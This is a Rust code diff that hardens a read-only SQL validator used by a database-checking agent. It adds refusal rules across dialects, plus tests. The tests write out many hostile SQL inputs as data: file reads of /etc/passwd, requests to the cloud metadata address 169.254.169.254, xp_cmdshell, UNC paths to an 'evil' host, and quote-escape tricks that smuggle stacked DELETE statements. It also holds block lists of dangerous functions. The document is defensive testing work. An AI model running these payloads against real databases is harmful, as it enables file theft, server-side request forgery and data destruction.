@@ -28,6 +28,11 @@ use crate::work::{
 };
 use std::collections::{HashMap, HashSet};
 
+mod forbidden;
+pub use forbidden::{
+    CLICKHOUSE_FORBIDDEN_CALLS, FORBIDDEN_ORACLE_MEMBER_PACKAGES, FORBIDDEN_SQL_FUNCTIONS_ALWAYS,
+};
+
 /// The alias a check's value is read under.
 pub const DATABASE_AGENT_VALUE_ALIAS: &str = "value";
 
@@ -676,6 +681,8 @@ const BACKSLASH_REFUSAL: &str = "Write a quote inside a text twice (''), not wit
      before it: databases read a backslash in two ways.";
 const RUN_COMMENT_REFUSAL: &str = "Take out the comment that begins with /*! or /*M!: some \
      databases run what is in it.";
+const LIMIT_HINT_REFUSAL: &str = "Take out the optimizer hint that changes a setting or a limit \
+     (SET_VAR, MAX_EXECUTION_TIME, RESOURCE_GROUP, MEMORY_QUOTA), or that holds a quote.";
 const NESTED_COMMENT_REFUSAL: &str =
     "Take out the comment inside a comment: databases read it in two ways.";
 const COMMENT_START_REFUSAL: &str = "Begin a comment with -- and a blank: without the blank, or \
@@ -686,6 +693,17 @@ const LINE_END_REFUSAL: &str = "End each line with a line feed (LF or CR LF): da
      carriage return (CR) alone in two ways.";
 const DOLLAR_QUOTE_REFUSAL: &str =
     "Write a text between single quotes ('), not between dollar signs ($$).";
+const ORACLE_ALT_QUOTE_REFUSAL: &str =
+    "Write a text between single quotes ('), not with Oracle alternative quotes (q'...').";
+const TRIPLE_QUOTE_REFUSAL: &str =
+    "Write a text between single quotes ('), not triple quotes (''' or \"\"\").";
+const CLICKHOUSE_EXTERNAL_REFUSAL: &str =
+    "The query calls an external or filesystem table function, or sets a setting that may lift a limit, which is not allowed in read-only ClickHouse queries.";
+const FORBIDDEN_FUNCTION_REFUSAL: &str =
+    "The query calls a server-side, filesystem, or network function that is not allowed in read-only queries.";
+const UNICODE_IDENT_REFUSAL: &str =
+    "PostgreSQL Unicode-escaped identifiers (U&\"...\") are not allowed in read-only queries.";
+
 const BRACKET_REFUSAL: &str = "Close every square bracket, and leave quotes and comments out of \
      them: databases read those in two ways.";
 const OPEN_END_REFUSAL: &str =
@@ -737,9 +755,14 @@ fn skip_line(
 }
 
 /// Skips a `/* ... */` block comment starting at `at`. Refuses the comments that a database runs
-/// (`/*!` MySQL and MariaDB, `/*M!` MariaDB, `/*T!` TiDB), nested `/*`, and unclosed block
+/// (`/*!` MySQL and MariaDB, `/*M!` MariaDB, `/*T!` TiDB), the MySQL and TiDB optimizer hints
+/// that lift a limit (`/*+ SET_VAR(max_execution_time=0) */`), nested `/*`, and unclosed block
 /// comments.
-fn skip_block_comment(chars: &[char], at: usize) -> Result<usize, &'static str> {
+fn skip_block_comment(
+    chars: &[char],
+    at: usize,
+    dialect: SqlReadOnlyDialect,
+) -> Result<usize, &'static str> {
     let is_run = match chars.get(at + 2) {
         Some('!') => true,
         Some(letter) => letter.is_ascii_alphabetic() && chars.get(at + 3) == Some(&'!'),
@@ -754,11 +777,34 @@ fn skip_block_comment(chars: &[char], at: usize) -> Result<usize, &'static str> 
             return Err(NESTED_COMMENT_REFUSAL);
         }
         if chars[i] == '*' && chars.get(i + 1) == Some(&'/') {
+            let is_mysql_hint = chars.get(at + 2) == Some(&'+')
+                && matches!(
+                    dialect,
+                    SqlReadOnlyDialect::MySql | SqlReadOnlyDialect::Generic
+                );
+            if is_mysql_hint && hint_lifts_a_limit(&chars[at + 3..i]) {
+                return Err(LIMIT_HINT_REFUSAL);
+            }
             return Ok(i + 2);
         }
         i += 1;
     }
     Err(OPEN_END_REFUSAL)
+}
+
+/// Whether the words of a MySQL or TiDB optimizer hint change a setting or a limit. One with a
+/// quote counts too: `*/` between quotes does not end the hint there.
+fn hint_lifts_a_limit(hint: &[char]) -> bool {
+    let text: String = hint.iter().collect::<String>().to_ascii_lowercase();
+    text.contains(['\'', '"', '`'])
+        || [
+            "set_var",
+            "max_execution_time",
+            "resource_group",
+            "memory_quota",
+        ]
+        .iter()
+        .any(|name| text.contains(name))
 }
 
 /// Skips a SQL Server `[...]` bracketed identifier starting at `at`. A doubled `]]` is an
@@ -826,10 +872,15 @@ fn ends_in_mssql_number_without_its_sign(before: &str) -> bool {
     is_money || has_exponent
 }
 
-/// Returns `true` when `chars[at..]` begins a PostgreSQL/Snowflake dollar-quoted string
-/// delimiter (`$$` or `$tag$` where `tag` matches PostgreSQL `dolq_start`/`dolq_cont`).
-/// Positional parameters (`$1`) and single-dollar identifiers (`v$session`) return `false`.
-fn is_dollar_quote_tag(chars: &[char], at: usize) -> bool {
+/// Returns `true` when `chars[at..]` begins a dollar-quoted / heredoc string delimiter
+/// (`$$` or `$tag$`) for `dialect`.
+/// - PostgreSQL (`dolq_start`/`dolq_cont`): leading char is letter, `_`, or non-ASCII (so `$1`
+///   positional params return `false`).
+/// - ClickHouse (`Lexer.cpp` `TokenType::HereDoc`): every tag char matches `isWordCharASCII`
+///   (`[A-Za-z0-9_]`), including leading ASCII digits (`$1$...$1$`).
+/// - Generic: union of PostgreSQL and ClickHouse rules (accepting leading ASCII digits as well)
+///   so `$1$...$1$` is refused conservatively across dialects.
+fn is_dollar_quote_tag(chars: &[char], at: usize, dialect: SqlReadOnlyDialect) -> bool {
     if chars.get(at) != Some(&'$') {
         return false;
     }
@@ -839,7 +890,14 @@ fn is_dollar_quote_tag(chars: &[char], at: usize) -> bool {
     if next == '$' {
         return true;
     }
-    if !(next.is_ascii_alphabetic() || next == '_' || !next.is_ascii()) {
+    let valid_start = match dialect {
+        SqlReadOnlyDialect::ClickHouse => next.is_ascii_alphanumeric() || next == '_',
+        SqlReadOnlyDialect::Generic => {
+            next.is_ascii_alphanumeric() || next == '_' || !next.is_ascii()
+        }
+        _ => next.is_ascii_alphabetic() || next == '_' || !next.is_ascii(),
+    };
+    if !valid_start {
         return false;
     }
     let mut i = at + 2;
@@ -848,7 +906,11 @@ fn is_dollar_quote_tag(chars: &[char], at: usize) -> bool {
         if c == '$' {
             return true;
         }
-        if !(c.is_ascii_alphanumeric() || c == '_' || !c.is_ascii()) {
+        let valid_cont = match dialect {
+            SqlReadOnlyDialect::ClickHouse => c.is_ascii_alphanumeric() || c == '_',
+            _ => c.is_ascii_alphanumeric() || c == '_' || !c.is_ascii(),
+        };
+        if !valid_cont {
             return false;
         }
         i += 1;
@@ -891,7 +953,7 @@ fn generic_bracket_is_ambiguous(chars: &[char], at: usize) -> bool {
         if (c == '-' && next == Some('-'))
             || (c == '/' && matches!(next, Some('*') | Some('/')))
             || c == '#'
-            || (c == '$' && is_dollar_quote_tag(chars, j))
+            || (c == '$' && is_dollar_quote_tag(chars, j, SqlReadOnlyDialect::Generic))
         {
             return true;
         }
@@ -919,20 +981,58 @@ pub fn has_balanced_parens(stripped_sql: &str) -> bool {
     depth == 0
 }
 
+/// Whether `before` ends in an Oracle alternative-quote prefix (`q`, `Q`, `nq`, or `NQ`)
+/// immediately before a single quote, not preceded by another identifier character.
+fn ends_with_oracle_q_prefix(before: &str) -> bool {
+    let mut rev = before.chars().rev();
+    let Some(last) = rev.next() else {
+        return false;
+    };
+    if !matches!(last, 'q' | 'Q') {
+        return false;
+    }
+    match rev.next() {
+        None => true,
+        Some(prev) if !is_of_a_word(prev) => true,
+        Some('n' | 'N') => rev.next().is_none_or(|before_n| !is_of_a_word(before_n)),
+        _ => false,
+    }
+}
+
 /// Dialect-aware comment and literal blanker: blanks comments, string literals, and quoted
 /// identifiers in one pass using `dialect`'s lexing rules so comments inside quotes, quotes
-/// inside comments, or dialect-specific syntax (`#`, MySQL `--<non-ws>`, PostgreSQL `$tag$`,
-/// SQL Server `[...]`) cannot smuggle stacked statements or write keywords. A word that `dialect`
-/// begins right after a number has a blank before it in what is left. What cannot be read in one
-/// way alone is refused, with a sentence that says why.
+/// inside comments, or dialect-specific syntax (`#`, MySQL `--<non-ws>`, PostgreSQL/ClickHouse
+/// `$tag$`, SQL Server `[...]`, Oracle `q'...'`, BigQuery triple quotes) cannot smuggle stacked
+/// statements or write keywords. A word that `dialect` begins right after a number has a blank
+/// before it in what is left. What cannot be read in one way alone is refused, with a sentence
+/// that says why.
 pub fn strip_sql_comments_and_literals_for_dialect(
     sql: &str,
     dialect: SqlReadOnlyDialect,
 ) -> Result<String, String> {
+    scan_sql_for_dialect(sql, dialect, false)
+}
+
+/// Like [`strip_sql_comments_and_literals_for_dialect`], but keeps double-quoted and backtick-
+/// quoted identifiers unquoted (surrounded by spaces) while still blanking comments, single-quoted
+/// strings, and dollar-quoted strings. Callers use this to catch quoted forbidden function calls
+/// such as `` `url`(...) ``, `"file"(...)`, or `` `load_file`(...) `` across every dialect.
+pub fn strip_sql_comments_and_string_literals_for_dialect(
+    sql: &str,
+    dialect: SqlReadOnlyDialect,
+) -> Result<String, String> {
+    scan_sql_for_dialect(sql, dialect, true)
+}
+
+fn scan_sql_for_dialect(
+    sql: &str,
+    dialect: SqlReadOnlyDialect,
+    keep_quoted_identifiers: bool,
+) -> Result<String, String> {
     if sql.contains('\0') {
         return Err(ZERO_CHARACTER_REFUSAL.to_string());
     }
-    if sql.contains("\\'") || sql.contains("\\\"") {
+    if sql.contains("\\'") || sql.contains("\\\"") || sql.contains("\\`") {
         return Err(BACKSLASH_REFUSAL.to_string());
     }
     let chars: Vec<char> = sql.chars().collect();
@@ -955,7 +1055,9 @@ pub fn strip_sql_comments_and_literals_for_dialect(
                 SqlReadOnlyDialect::Generic if !mysql_sep => {
                     return Err(COMMENT_START_REFUSAL.to_string());
                 }
-                SqlReadOnlyDialect::MsSql if ends_in_mssql_number_without_its_sign(&out) => {
+                SqlReadOnlyDialect::MsSql
+                    if !keep_quoted_identifiers && ends_in_mssql_number_without_its_sign(&out) =>
+                {
                     return Err(NUMBER_SIGN_REFUSAL.to_string());
                 }
                 _ => {
@@ -984,20 +1086,32 @@ pub fn strip_sql_comments_and_literals_for_dialect(
         if ch == '\\' && dialect == SqlReadOnlyDialect::MsSql {
             return Err(BACKSLASH_REFUSAL.to_string());
         }
-        if ch == '/' && next == Some('/') && dialect == SqlReadOnlyDialect::Generic {
-            return Err(COMMENT_START_REFUSAL.to_string());
+        if ch == '/' && next == Some('/') {
+            match dialect {
+                SqlReadOnlyDialect::ClickHouse => {
+                    out.push(' ');
+                    i = skip_line(&chars, i + 2, dialect)?;
+                    continue;
+                }
+                SqlReadOnlyDialect::Generic => {
+                    return Err(COMMENT_START_REFUSAL.to_string());
+                }
+                _ => {}
+            }
         }
         if ch == '/' && next == Some('*') {
             out.push(' ');
-            i = skip_block_comment(&chars, i)?;
+            i = skip_block_comment(&chars, i, dialect)?;
             continue;
         }
         if ch == '$'
             && matches!(
                 dialect,
-                SqlReadOnlyDialect::Postgres | SqlReadOnlyDialect::Generic
+                SqlReadOnlyDialect::Postgres
+                    | SqlReadOnlyDialect::ClickHouse
+                    | SqlReadOnlyDialect::Generic
             )
-            && is_dollar_quote_tag(&chars, i)
+            && is_dollar_quote_tag(&chars, i, dialect)
         {
             // After a name or a number the dollar sign may be a part of it, and what is not ASCII is
             // a part of a name.
@@ -1024,12 +1138,27 @@ pub fn strip_sql_comments_and_literals_for_dialect(
         if ch == '[' {
             match dialect {
                 SqlReadOnlyDialect::MsSql => {
-                    out.push('[');
-                    out.push(']');
-                    match skip_mssql_bracket_identifier(&chars, i) {
-                        Some(end) => i = end,
-                        None => return Err(OPEN_END_REFUSAL.to_string()),
+                    let Some(end) = skip_mssql_bracket_identifier(&chars, i) else {
+                        return Err(OPEN_END_REFUSAL.to_string());
+                    };
+                    if keep_quoted_identifiers {
+                        out.push(' ');
+                        let mut j = i + 1;
+                        let inner_end = end.saturating_sub(1);
+                        while j < inner_end {
+                            out.push(chars[j]);
+                            if chars[j] == ']' && chars.get(j + 1) == Some(&']') {
+                                j += 2;
+                            } else {
+                                j += 1;
+                            }
+                        }
+                        out.push(' ');
+                    } else {
+                        out.push('[');
+                        out.push(']');
                     }
+                    i = end;
                     continue;
                 }
                 SqlReadOnlyDialect::Generic if generic_bracket_is_ambiguous(&chars, i) => {
@@ -1039,12 +1168,69 @@ pub fn strip_sql_comments_and_literals_for_dialect(
             }
         }
         if matches!(ch, '\'' | '"' | '`') {
-            out.push(ch);
-            out.push(ch);
-            match skip_quoted(&chars, i, ch) {
-                Some(end) => i = end,
-                None => return Err(OPEN_END_REFUSAL.to_string()),
+            if ch == '"'
+                && matches!(
+                    dialect,
+                    SqlReadOnlyDialect::Postgres | SqlReadOnlyDialect::Generic
+                )
+                && i >= 2
+                && chars[i - 1] == '&'
+                && matches!(chars[i - 2], 'u' | 'U')
+                && i.checked_sub(3)
+                    .is_none_or(|prev| !is_of_a_word(chars[prev]) && chars[prev] != '$')
+            {
+                return Err(UNICODE_IDENT_REFUSAL.to_string());
             }
+            if ch == '\''
+                && matches!(
+                    dialect,
+                    SqlReadOnlyDialect::Oracle | SqlReadOnlyDialect::Generic
+                )
+                && ends_with_oracle_q_prefix(&out)
+            {
+                return Err(ORACLE_ALT_QUOTE_REFUSAL.to_string());
+            }
+            if matches!(ch, '\'' | '"')
+                && dialect == SqlReadOnlyDialect::Generic
+                && chars.get(i + 1) == Some(&ch)
+                && chars.get(i + 2) == Some(&ch)
+            {
+                return Err(TRIPLE_QUOTE_REFUSAL.to_string());
+            }
+            let Some(end) = skip_quoted(&chars, i, ch) else {
+                return Err(OPEN_END_REFUSAL.to_string());
+            };
+            // ClickHouse and BigQuery interpret backslash escapes (such as `\x75`, `\u0075`,
+            // or `\``) inside BOTH double-quoted and backtick-quoted identifiers; refuse any
+            // backslash inside quoted identifiers on those dialects so identifiers cannot
+            // desynchronize or smuggle forbidden calls.
+            if matches!(ch, '`' | '"')
+                && matches!(
+                    dialect,
+                    SqlReadOnlyDialect::ClickHouse | SqlReadOnlyDialect::Generic
+                )
+                && chars[i + 1..end.saturating_sub(1)].contains(&'\\')
+            {
+                return Err(BACKSLASH_REFUSAL.to_string());
+            }
+            if keep_quoted_identifiers && matches!(ch, '"' | '`') {
+                out.push(' ');
+                let mut j = i + 1;
+                let inner_end = end.saturating_sub(1);
+                while j < inner_end {
+                    out.push(chars[j]);
+                    if chars[j] == ch && chars.get(j + 1) == Some(&ch) {
+                        j += 2;
+                    } else {
+                        j += 1;
+                    }
+                }
+                out.push(' ');
+            } else {
+                out.push(ch);
+                out.push(ch);
+            }
+            i = end;
             continue;
         }
         out.push(ch);
@@ -1187,7 +1373,23 @@ pub fn beyond_one_select(stripped: &str, dialect: SqlReadOnlyDialect) -> Option<
             && !(is_after(&["row", "rows"])
                 && is_any(next, &["first", "next"])
                 && !is_any(Some(index + 2), &["from"]));
-        if (is_any(this, &MSSQL_STATEMENTS) && !is_hint) || ends_conversation || reads_cursor {
+        // Additional T-SQL statement starters that do not require semicolons.
+        let extra_tsql_stmt = (is_any(this, &["disable", "enable"]) && is_any(next, &["trigger"]))
+            || (is_any(this, &["send"]) && is_any(next, &["on"]))
+            || (is_any(this, &["move", "get"]) && is_any(next, &["conversation"]))
+            || (is_any(this, &["receive"])
+                && depth <= 0
+                && !before.ends_with('.')
+                && !is_after(&["as", "select", ","]))
+            || (is_any(this, &["throw"])
+                && depth <= 0
+                && !before.ends_with('.')
+                && !is_after(&["as", "select", ","]));
+        if (is_any(this, &MSSQL_STATEMENTS) && !is_hint)
+            || ends_conversation
+            || reads_cursor
+            || extra_tsql_stmt
+        {
             return Some(word);
         }
         let joins = &["union", "all", "except", "intersect"];
@@ -1232,7 +1434,152 @@ pub fn check_custom_sql_for_dialect(
     if holds_write_word(without_strings) || beyond_one_select(without_strings, dialect).is_some() {
         return refuse(WRITE_REFUSAL);
     }
+    let with_idents = strip_sql_comments_and_string_literals_for_dialect(sql, dialect)
+        .map_err(DatabaseAgentRefusal)?;
+    if find_forbidden_sql_function(sql, &with_idents).is_some() {
+        return refuse(FORBIDDEN_FUNCTION_REFUSAL);
+    }
+    if dialect == SqlReadOnlyDialect::ClickHouse
+        && (sets_clickhouse_limits_inline(&with_idents)
+            || has_clickhouse_forbidden_call(&with_idents))
+    {
+        return refuse(CLICKHOUSE_EXTERNAL_REFUSAL);
+    }
     Ok(sql.to_string())
+}
+
+/// The forbidden server-side, filesystem or network function that `sql` calls: one of
+/// [`FORBIDDEN_SQL_FUNCTIONS_ALWAYS`], a quoted system procedure (`sp_*`/`xp_*`; unquoted ones are
+/// words that write) or a Snowflake `SYSTEM$*` helper. `with_idents` is `sql` with its comments and
+/// strings blanked and its quoted identifiers kept. A table or a column of such a name is no call.
+pub fn find_forbidden_sql_function<'a>(sql: &str, with_idents: &'a str) -> Option<&'a str> {
+    ascii_words(with_idents).into_iter().find_map(|(at, word)| {
+        let lower = word.to_ascii_lowercase();
+        let after = &with_idents[at + word.len()..];
+        let is_forbidden = if lower == "system" && after.starts_with('$') {
+            true
+        } else if lower == READS_EVENT_FILES {
+            is_forbidden_sql_call(&lower, after) && !reads_event_files_of_its_own(sql, after)
+        } else {
+            is_forbidden_sql_call(&lower, after)
+        };
+        is_forbidden.then_some(word)
+    })
+}
+
+/// Whether `name` (in lower case), with `after` behind it, calls a function no read may call.
+/// Oracle calls some without parentheses, as a member of their package.
+pub fn is_forbidden_sql_call(name: &str, after: &str) -> bool {
+    let after = after.trim_start();
+    if after.starts_with('(') {
+        return FORBIDDEN_SQL_FUNCTIONS_ALWAYS.contains(&name)
+            || ((name.starts_with("xp_") || name.starts_with("sp_")) && name.len() > 3);
+    }
+    after.starts_with('.') && FORBIDDEN_ORACLE_MEMBER_PACKAGES.contains(&name)
+}
+
+/// SQL Server's reader of extended event files, which monitors of deadlocks call.
+const READS_EVENT_FILES: &str = "fn_xe_file_target_read_file";
+
+/// Whether the call of [`READS_EVENT_FILES`] with `after` behind its name names the files in a
+/// text of its own, and no text of the query names another computer: SQL Server would sign in
+/// there.
+fn reads_event_files_of_its_own(sql: &str, after: &str) -> bool {
+    let Some(first) = after.trim_start().strip_prefix('(').map(str::trim_start) else {
+        return false;
+    };
+    let first = first.strip_prefix(['N', 'n']).unwrap_or(first);
+    first
+        .strip_prefix("''")
+        .is_some_and(|rest| rest.trim_start().starts_with([',', ')']))
+        && !sql.contains("\\\\")
+        && !sql.contains("//")
+        && !sql.contains("\\/")
+        && !sql.contains("/\\")
+}
+
+/// The settings a ClickHouse query may set itself (`SETTINGS final = 1`): how it is read, and
+/// never what it may do or how much it may take.
+const CLICKHOUSE_INLINE_SETTINGS: [&str; 17] = [
+    "aggregate_functions_null_for_empty",
+    "any_join_distinct_right_table_keys",
+    "distributed_product_mode",
+    "final",
+    "force_index_by_date",
+    "force_primary_key",
+    "group_by_use_nulls",
+    "join_algorithm",
+    "join_use_nulls",
+    "max_threads",
+    "optimize_aggregation_in_order",
+    "optimize_move_to_prewhere",
+    "optimize_read_in_order",
+    "prefer_localhost_replica",
+    "session_timezone",
+    "skip_unavailable_shards",
+    "transform_null_in",
+];
+
+/// Whether comment-and-string-stripped ClickHouse SQL (with quoted identifiers unquoted) sets
+/// anything but [`CLICKHOUSE_INLINE_SETTINGS`] in a `SETTINGS <name> = ..., <name> = ...` clause.
+pub fn sets_clickhouse_limits_inline(with_idents: &str) -> bool {
+    ascii_words(with_idents)
+        .into_iter()
+        .filter(|(_, word)| word.eq_ignore_ascii_case("settings"))
+        .any(|(at, word)| {
+            let mut rest = with_idents[at + word.len()..].trim_start();
+            loop {
+                let name_length = rest
+                    .bytes()
+                    .take_while(|byte| byte.is_ascii_alphanumeric() || matches!(byte, b'_' | b'.'))
+                    .count();
+                let (name, after) = rest.split_at(name_length);
+                let after = after.trim_start();
+                // `custom . flag` too: whatever is assigned and is not of the list.
+                let is_known =
+                    CLICKHOUSE_INLINE_SETTINGS.contains(&name.to_ascii_lowercase().as_str());
+                if name.is_empty() {
+                    return false;
+                }
+                if after.starts_with('.') || (after.starts_with('=') && !is_known) {
+                    return true;
+                }
+                let Some(next) = after_the_next_comma(after) else {
+                    return false;
+                };
+                rest = next.trim_start();
+            }
+        })
+}
+
+/// What follows the next comma of `text` outside parentheses, or `None` where they close or the
+/// text ends first.
+fn after_the_next_comma(text: &str) -> Option<&str> {
+    let mut depth = 0u32;
+    for (at, byte) in text.bytes().enumerate() {
+        match byte {
+            b'(' | b'[' | b'{' => depth += 1,
+            b')' | b']' | b'}' => depth = depth.checked_sub(1)?,
+            b',' if depth == 0 => return Some(&text[at + 1..]),
+            _ => {}
+        }
+    }
+    None
+}
+
+/// Whether comment-and-string-stripped ClickHouse SQL (preserving quoted identifiers) calls an
+/// external/filesystem table function such as `url(...)`, `` `url`(...) ``, or `"file"(...)`.
+pub fn has_clickhouse_forbidden_call(with_idents: &str) -> bool {
+    for (at, word) in ascii_words(with_idents) {
+        let lower = word.to_ascii_lowercase();
+        if CLICKHOUSE_FORBIDDEN_CALLS.contains(&lower.as_str()) {
+            let after = with_idents[at + word.len()..].trim_start();
+            if after.starts_with('(') {
+                return true;
+            }
+        }
+    }
+    false
 }
 
 /// Validates a custom read-only SQL query for a [`DatabaseAgentEngine`].
@@ -1575,6 +1922,59 @@ mod tests {
         }
     }
 
+    /// Names of forbidden functions as tables and columns, functions that only list, hints that
+    /// lift no limit and settings of how a query is read.
+    #[test]
+    fn reading_that_only_looks_like_more_is_let_through() {
+        use SqlReadOnlyDialect::{ClickHouse, MsSql, MySql, Oracle, Postgres};
+        for (sql, dialect) in [
+            ("SELECT count(*) FROM http_request", Postgres),
+            ("SELECT read_files, xmltype FROM jobs", MySql),
+            ("SELECT [sp_id], [xp_total] FROM players", MsSql),
+            ("SELECT \"xp_total\" FROM players", Postgres),
+            ("SELECT sum(size) FROM pg_ls_waldir()", Postgres),
+            (
+                "SELECT count(*) FROM sys.fn_xe_file_target_read_file(N'system_health*.xel', NULL, NULL, NULL)",
+                MsSql,
+            ),
+            ("SELECT /*+ INDEX(e idx) */ 1 FROM e", Oracle),
+            ("SELECT /*+ SeqScan(e) */ 1 FROM e", Postgres),
+            ("SELECT /*+ NO_ICP(e) */ 1 FROM e", MySql),
+            ("SELECT count() FROM e SETTINGS max_threads = 2, final = 1", ClickHouse),
+            ("SELECT count() FROM clusterAllReplicas('c', system.parts)", ClickHouse),
+        ] {
+            assert_eq!(
+                check_custom_sql_for_dialect(sql, dialect).map_err(|refusal| refusal.0),
+                Ok(sql.to_string()),
+                "{sql}"
+            );
+        }
+        for (sql, dialect) in [
+            ("SELECT * FROM http_request ('http://x')", Postgres),
+            ("SELECT [xp_cmdshell] ('dir')", MsSql),
+            ("SELECT utl_inaddr.get_host_name FROM dual", Oracle),
+            (
+                "SELECT * FROM sys.fn_xe_file_target_read_file('\\\\evil\\share\\a.xel', NULL, NULL, NULL)",
+                MsSql,
+            ),
+            (
+                "SELECT * FROM sys.fn_xe_file_target_read_file(CONCAT(CHAR(92), CHAR(92), 'evil'), NULL, NULL, NULL)",
+                MsSql,
+            ),
+            ("SELECT /*+ MAX_EXECUTION_TIME(0) */ 1", MySql),
+            ("SELECT /*+ INDEX(`*/` x) */ 1", MySql),
+            ("SELECT 1 SETTINGS max_threads = 2, readonly = 0", ClickHouse),
+            ("SELECT 1 SETTINGS final, max_execution_time = 0", ClickHouse),
+            ("SELECT 1 SETTINGS max_threads = [1, 2], max_memory_usage = 0", ClickHouse),
+            ("SELECT * FROM clusterAllReplicas('c', url('http://x'))", ClickHouse),
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(sql, dialect).is_err(),
+                "must refuse: {sql}"
+            );
+        }
+    }
+
     #[test]
     fn checks_are_built_as_node_built_them() -> Result<(), DatabaseAgentRefusal> {
         let pg = DatabaseAgentEngine::Postgresql;
@@ -1729,7 +2129,8 @@ mod tests {
         )
         .is_ok());
 
-        // ClickHouse: `#` is a line comment.
+        // ClickHouse: `#` is a line comment, `$tag$...$tag$` is a heredoc string literal, and
+        // external/filesystem table functions or inline SETTINGS are refused even when quoted.
         assert!(check_custom_sql_for_dialect(
             "SELECT 1 # '\n; DROP TABLE users # '",
             SqlReadOnlyDialect::ClickHouse
@@ -1740,6 +2141,50 @@ mod tests {
             SqlReadOnlyDialect::ClickHouse
         )
         .is_ok());
+        for bad_ch in [
+            "SELECT $$'$$, * FROM url($$http://169.254.169.254/latest/meta-data/$$, $$RawBLOB$$) -- '",
+            "SELECT * FROM `url`('http://169.254.169.254/', 'RawBLOB')",
+            r#"SELECT * FROM "file"('/etc/passwd', 'RawBLOB')"#,
+            "SELECT $$'$$) AS oneuptime_check SETTINGS max_execution_time = 0 -- '",
+            "SELECT count() FROM events SETTINGS max_execution_time = 0",
+            "SELECT $$unterminated",
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(bad_ch, SqlReadOnlyDialect::ClickHouse).is_err(),
+                "ClickHouse must refuse: {bad_ch}"
+            );
+        }
+        assert!(check_custom_sql_for_dialect(
+            "SELECT $$hello$$, settings FROM events WHERE settings = 1",
+            SqlReadOnlyDialect::ClickHouse
+        )
+        .is_ok());
+
+        // Oracle alternative quotes (q'...' / nq'...') and BigQuery triple quotes (''' / """)
+        // must fail closed rather than desynchronizing skip_quoted.
+        for bad_oracle in [
+            "SELECT q'[']' AS a) oneuptime_check UNION ALL SELECT * FROM dual -- '",
+            "SELECT Q'[']' FROM dual",
+            "SELECT nq'!a'b!' FROM dual",
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(bad_oracle, SqlReadOnlyDialect::Oracle).is_err(),
+                "Oracle must refuse: {bad_oracle}"
+            );
+            assert!(
+                check_custom_sql_for_dialect(bad_oracle, SqlReadOnlyDialect::Generic).is_err(),
+                "Generic must refuse Oracle alt-quote: {bad_oracle}"
+            );
+        }
+        for bad_bq in [
+            "SELECT '''x'y''' AS a) AS oneuptime_check UNION ALL SELECT 1 -- '",
+            r#"SELECT """x"y""" AS a) AS oneuptime_check -- ""#,
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(bad_bq, SqlReadOnlyDialect::Generic).is_err(),
+                "Generic must refuse triple-quoted literal: {bad_bq}"
+            );
+        }
 
         // Postgres: `#` is a JSONB/XOR operator (NOT a comment!), `$tag$` quotes a text, `$1` is a
         // parameter.
@@ -2211,6 +2656,174 @@ mod tests {
             SqlReadOnlyDialect::MySql
         );
         assert!(strip("SELECT /* outer /* inner */ */ 1").is_err());
+
+        // Round 2 regression tests (R2-DB-001..R2-DB-005):
+        // 1) Backtick backslash-escape parity flip & hex escapes inside backticks.
+        for evil in [
+            "SELECT `a\\``) AS x; DELETE FROM t WHERE 1=1; SELECT * FROM (SELECT 1 -- `",
+            "SELECT * FROM `\\x75rl`('http://169.254.169.254/')",
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(evil, SqlReadOnlyDialect::ClickHouse).is_err(),
+                "expected ClickHouse backtick backslash bypass blocked: {evil}"
+            );
+            assert!(
+                check_custom_sql_for_dialect(evil, SqlReadOnlyDialect::Generic).is_err(),
+                "expected Generic backtick backslash bypass blocked: {evil}"
+            );
+        }
+        // 2) ClickHouse quoted/dotted inline SETTINGS and expanded external table functions.
+        for ch_blocked in [
+            "SELECT 1 SETTINGS \"max_execution_time\" = 0",
+            "SELECT 1 SETTINGS `max_execution_time` = 0",
+            "SELECT 1 SETTINGS custom.flag = 1",
+            "SELECT * FROM urlCluster('default', 'http://169.254.169.254/')",
+            "SELECT * FROM fileCluster('default', '/etc/passwd')",
+            "SELECT * FROM sqlite('/tmp/a.db', 't')",
+            "SELECT * FROM mongodb('127.0.0.1:27017', 'db', 'c', 'u', 'p')",
+            "SELECT * FROM redis('127.0.0.1:6379', 'k')",
+            "SELECT * FROM executablePool('cat', 'TabSeparated', 's String')",
+            "SELECT * FROM icebergS3('https://bucket/t')",
+            "SELECT * FROM deltaLake('https://bucket/t')",
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(ch_blocked, SqlReadOnlyDialect::ClickHouse).is_err(),
+                "expected ClickHouse query blocked: {ch_blocked}"
+            );
+        }
+        // 3) Forbidden PG/MySQL/MSSQL/Oracle/Databricks/Snowflake functions & MSSQL [...] unquoting.
+        for fn_blocked in [
+            (
+                "SELECT pg_read_file('/etc/passwd')",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            (
+                "SELECT U&\"pg_read_file\"('/etc/passwd')",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            (
+                "SELECT dblink_exec('host=127.0.0.1', 'DELETE FROM t')",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            ("SELECT LOAD_FILE('/etc/passwd')", SqlReadOnlyDialect::MySql),
+            (
+                "SELECT * FROM sys.[fn_get_audit_file]('\\\\evil\\s\\*', DEFAULT, DEFAULT)",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT * FROM sys.[dm_os_file_exists]('C:\\Windows\\win.ini')",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT UTL_HTTP.REQUEST('http://169.254.169.254/') FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            (
+                "SELECT SYSTEM$CANCEL_QUERY('abc')",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM read_files('/mnt/secrets')",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM \"\\x75rl\"('http://169.254.169.254/', RawBLOB)",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT * FROM \"\\u0075rl\"('http://169.254.169.254/', RawBLOB)",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM gcsCluster('c', 'https://storage.googleapis.com/b/f')",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT SYS.URIFACTORY.GETURI('http://169.254.169.254/').GETCLOB() FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            (
